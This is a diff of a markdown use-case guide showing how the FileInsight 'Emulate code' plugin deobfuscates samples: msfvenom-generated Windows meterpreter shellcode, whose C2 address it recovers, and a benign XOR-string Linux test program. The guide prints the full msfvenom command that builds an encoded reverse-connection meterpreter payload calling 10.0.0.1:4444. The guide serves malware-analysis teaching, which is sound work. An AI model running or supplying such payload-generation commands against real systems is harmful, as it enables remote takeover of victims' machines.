@@ -1,34 +1,40 @@
-In this use case, I analyzed two sample files to show capability of "Emulate code" plugin.
+In this use case, Two sample files are analyzed to show capability of "Emulate code" plugin.
 
 ## First sample file (obfuscated Windows shellcode)
-The first sample file is an obfuscated Windows shellcode file (obfuscated-windows-shellcode.bin). It was generated with msfvenom.
+The first sample file is an obfuscated Windows shellcode file (obfuscated-windows-shellcode.bin). It is generated with msfvenom.
 
-```shell
-$ msfvenom -a x86 --platform windows -p windows/x86/meterpreter/reverse_tcp -e x86/xor_dynamic --format raw -o obfuscated-windows-shellcode.bin LHOST=10.0.0.1 LPORT=4444
-$
+```bash
+root@kali:~# msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_https -e x86/xor_dynamic --format raw -o obfuscated-windows-shellcode.bin LHOST=10.0.0.1 LPORT=4444
+Found 1 compatible encoders
+Attempting to encode payload with 1 iterations of x86/xor_dynamic
+x86/xor_dynamic succeeded with size 527 (iteration=0)
+x86/xor_dynamic chosen with final size 527
+Payload size: 527 bytes
+Saved as: obfuscated-windows-shellcode.bin
+root@kali:~#
 ```
 
-The content of obfuscated-windows-shellcode.bin was like this.
+The content of obfuscated-windows-shellcode.bin is like this.
 
 ![1.png](images/use-case-5/1.png)
 
-I used Disassembe plugin to disassemble the shellcode.
+Use Disassembe plugin to disassemble the shellcode.
 
 ![2.png](images/use-case-5/2.png)
 
-I selected x86 for CPU architecture. Disassemble plugin is powered by [Capstone](https://www.capstone-engine.org/) and supports disassembly of x64, x86, ARM, ARM64, MIPS, PowerPC, PowerPC64 and SPARC.
+Select x86 for CPU architecture. Disassemble plugin is powered by [Capstone](https://www.capstone-engine.org/) and supports disassembly of code of x64, x86, ARM, ARM64, MIPS, PowerPC, PowerPC64 and SPARC.
 
 ![3.png](images/use-case-5/3.png)
 
-The shellcode was disassembled. It decodes itself and jumps to decoded code.
+The shellcode is disassembled. It decodes itself and jumps to decoded code.
 
 ![4.png](images/use-case-5/4.png)
 
-The location of the end of disassembly was offset 0x5d.
+The location of the end of disassembly is offset 0x5d and it is bookmarked with red.
 
 ![5.png](images/use-case-5/5.png)
 
-I used "Emulate code" plugin to see behavior of the shellcode.
+Use "Emulate code" plugin to see behavior of the shellcode.
 
 ![6.png](images/use-case-5/6.png)
 
@@ -39,11 +45,11 @@ I used "Emulate code" plugin to see behavior of the shellcode.
 
 ![7.png](images/use-case-5/7.png)
 
-Emulation trace was shown in Output pane and memory dumps were taken and shown in new tabs. Regions that contained non-zero value were bookmarked to make it easy to jump to the regions.
+Emulation trace is shown in Output pane and memory dumps are taken and shown in new tabs. Regions that contains non-zero value are bookmarked to make it easy to jump to the regions.
 
 ![8.png](images/use-case-5/8.png)
 
-The trace was as follows. I was able to know that C2 server IP address was 10.0.0.1 and port number was 4444 from arguments of InternetConnectA().
+The trace is as follows. It is found that C2 server IP address is 10.0.0.1 and port number is 4444 from the arguments of InternetConnectA().
 
 ```
 Emulated the whole file as shellcode.
@@ -125,7 +131,7 @@ Added bookmarks to the region that contains non-zero value.
 Memory dumps after execution are shown in the new "Memory dump" tabs.
 ```
 
-The memory region "[shellcode_base]" contained deobfuscated shellcode and user agent string "Mozilla/5.0 (Windows NT 6.1; Trident/7.0; rv:11.0) like Gecko" and C2 server IP address "10.0.0.1" were visible.
+The memory region "[shellcode_base]" (Memory dump 0) contains deobfuscated shellcode and user agent string "Mozilla/5.0 (Windows NT 6.1; Trident/7.0; rv:11.0) like Gecko", and C2 server IP address "10.0.0.1" are visible.
 
 ![9.png](images/use-case-5/9.png)
 
@@ -134,7 +140,7 @@ The memory region "[shellcode_base]" contained deobfuscated shellcode and user a
 ***
 
 ## Second sample file (Linux executable file with obfuscated text strings)
-The second sample file is a Linux executable file that I created for this use case. The file was compiled from the following simple C code. The first text string is created by setting characters one by one to prevent from revealing the text string with strings command or something like that. The second text strings was obfuscated with XOR.
+The second sample file is a Linux executable file that is created for this use case. The file is compiled from the following simple C code. There are two obfuscated text strings in this code. The first text string is created by setting characters one by one to prevent from revealing the text string with strings command or something like that. The second text strings is obfuscated with XOR. The second text string is decoded and stored in the array "plain".
 
 ```C
 #include <stdio.h>
@@ -198,26 +204,26 @@ int main(int argc, char *argv[])
 }
 ```
 
-I opend the executable file (heap-string) with FileInsight.
+Open the executable file (heap-string) with FileInsight.
 
 ![10.png](images/use-case-5/10.png)
 
-I used "Emulate code" plugin.
+Use "Emulate code" plugin.
 
 ![11.png](images/use-case-5/11.png)
 
-Setting of plugin was as follows:
+Setting of plugin is as follows:
 
 ![12.png](images/use-case-5/12.png)
 
-The memory region "[brk]" contained deobfuscated text strings. The first one was "This message only exists in memory." and the second one was "This message is obfuscated with XOR."
+The memory region "[brk]" (Memory dump 4) contains deobfuscated text strings. The first one is "This message only exists in memory." and the second one is "This message is obfuscated with XOR."
 
 ![13.png](images/use-case-5/13.png)
 
 ![14.png](images/use-case-5/14.png)
 
-"Emulate code" can be used for finding deobfuscated text strings. 😎 Though I also created another version of this sample C code that stores text strings in stack, "Emulate code" plugin was able to reveal only part of deobfuscated text strings. 😅 So this example was a very successful case. "Emulate code" plugin is just a simple front end of Qiling Framework and sometimes fails emulation due to various reasons such as unimplemented APIs and necessisy of register value initialization. For such cases, please write your own emulation Python script with Qiling Framework. Qiling Framework is very powerful framework and there are [many writeups of malware analysis](https://github.com/qilingframework/qiling/issues/134) with it.
+"Emulate code" can be used for finding deobfuscated text strings. 😎 However, "Emulate code" plugin is able to reveal only part of deobfuscated text strings with another version of this sample C code that stores text strings in stack. 😅 So this example is a fortunate case. "Emulate code" plugin is a simple front end of Qiling Framework and sometimes fails emulation due to various reasons such as unimplemented APIs and necessity of register value initialization. For such cases, please write your own emulation Python script with Qiling Framework. Qiling Framework is very powerful framework and there are [many writeups of malware analysis](https://github.com/qilingframework/qiling/issues/134) with it.
 
 ### Note
-I used "Emulate code" plugin that was slightly modified to get memory dump of "[brk]" memory region after release of FileInsight-plugins version 2.10. If you use version 2.10 and you would like to try these examples in your environment, please replace plugins\Operations\Misc\emulate_code.py with [new one](https://github.com/nmantani/FileInsight-plugins/blob/master/plugins/Operations/Misc/emulate_code.py).
+"Emulate code" plugin used in this use case is slightly modified after release of FileInsight-plugins version 2.10 to get memory dump of "[brk]" memory region. If you use version 2.10 and you would like to try these examples in your environment, please replace plugins\Operations\Misc\emulate_code.py with [new one](https://github.com/nmantani/FileInsight-plugins/blob/master/plugins/Operations/Misc/emulate_code.py).
 
